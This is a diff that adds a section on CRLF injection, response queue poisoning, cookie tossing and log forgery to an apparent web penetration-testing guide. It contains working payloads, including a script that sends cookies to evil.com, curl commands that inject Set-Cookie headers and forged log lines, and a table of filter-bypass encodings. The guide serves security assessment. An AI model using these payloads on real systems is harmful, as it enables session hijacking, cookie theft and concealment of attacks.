@@ -119,7 +119,104 @@ Flag any test skipped because it could poison a cache or affect another user.
 - Note the exact request count and any check skipped for safety.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques: CRLF Desync & Response Queue Poisoning (2025-2026)
+
+### CRLF-Based Response Queue Poisoning
+
+A new class (PortSwigger/TurtleSec, 2026) uses consecutive CRLF sequences to split
+responses in a way that bypasses classic double-CRLF defenses. The result is response
+queue poisoning — each user gets the response meant for the previous request.
+
+```
+# Classic CRLF (often blocked):
+GET /redirect?url=http://target.com%0d%0aInjected-Header:%20value HTTP/1.1
+
+# New consecutive-CRLF splitting:
+GET /redirect?url=http://target.com%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0a
+Content-Type:%20text/html%0d%0a%0d%0a<script>document.location='https://evil.com/'+document.cookie</script> HTTP/1.1
+```
+
+### Response Queue Desynchronization Flow
+
+```
+Attacker → Front-end proxy → Back-end server
+
+1. Attacker sends request with CRLF payload
+2. Back-end interprets the injected response as a complete HTTP response
+3. The REAL response to attacker's request stays in the queue
+4. Next legitimate user's request gets the attacker's injected response
+5. The legitimate response goes to the NEXT user → chain continues
+```
+
+### Impact Escalation
+
+```
+CRLF injection → Response splitting → Response queue poisoning → Mass session hijack
+
+# Step 1: Confirm CRLF injection
+curl -v "https://target.com/redirect?url=http://x%0d%0aX-Test:%20injected"
+# Look for X-Test header in response
+
+# Step 2: Inject a full response with Set-Cookie
+curl -v "https://target.com/redirect?url=http://x%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0a\
+Set-Cookie:%20session=attacker_session%0d%0aContent-Type:%20text/html%0d%0a%0d%0a\
+<html>Poisoned</html>"
+
+# Step 3: If queue poisoning works, the NEXT user gets the injected response
+# with the attacker's Set-Cookie, overwriting their session
+```
+
+### Cookie Tossing via CRLF
+
+Inject cookies that override legitimate session cookies:
+
+```
+# Inject a cookie with a more specific path
+%0d%0aSet-Cookie:%20session=evil;%20Path=/admin;%20HttpOnly
+
+# Inject a cookie for a parent domain
+%0d%0aSet-Cookie:%20session=evil;%20Domain=.target.com;%20Path=/
+```
+
+### Log Injection & Log Forgery
+
+```bash
+# Inject fake log entries via CRLF in logged parameters
+# User-Agent, Referer, or any header that gets logged
+curl -H "User-Agent: Mozilla/5.0%0d%0a192.168.1.1 - admin [date] \"GET /admin HTTP/1.1\" 200" \
+  https://target.com/
+
+# If logs are parsed by SIEM/monitoring tools, this can:
+# - Create false access records
+# - Trigger false alerts
+# - Hide real attack traffic
+```
+
+### Bypass Patterns
+
+| Defense | Bypass |
+|---|---|
+| `%0d%0a` stripped | Try `%0d`, `%0a` alone, `%E5%98%8A%E5%98%8D` (Unicode CRLF) |
+| URL encoding blocked | Try double encoding: `%250d%250a` |
+| `\r\n` blocked | Try `\n` alone (some servers accept LF without CR) |
+| Header injection blocked | Try in cookie value, User-Agent, Referer contexts |
+| WAF blocks CRLF | Try `%c0%8d%c0%8a` (overlong UTF-8 encoding) |
+| Response splitting blocked | Try CRLF in request body for second-order injection |
+
+### Severity Assessment
+
+| Finding | Severity |
+|---|---|
+| CRLF → response queue poisoning (mass session hijack) | Critical |
+| CRLF → response splitting → XSS | High |
+| CRLF → cookie injection → session fixation | High |
+| CRLF → cache poisoning via split response | High |
+| CRLF → header injection (non-sensitive) | Medium |
+| CRLF → log injection/forgery | Low-Medium |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger/TurtleSec, "CRLF Desync Attack" (2026)
+- GBHackers, "New CRLF Desync Attack Lets Hackers Steal HTTPOnly Cookies"
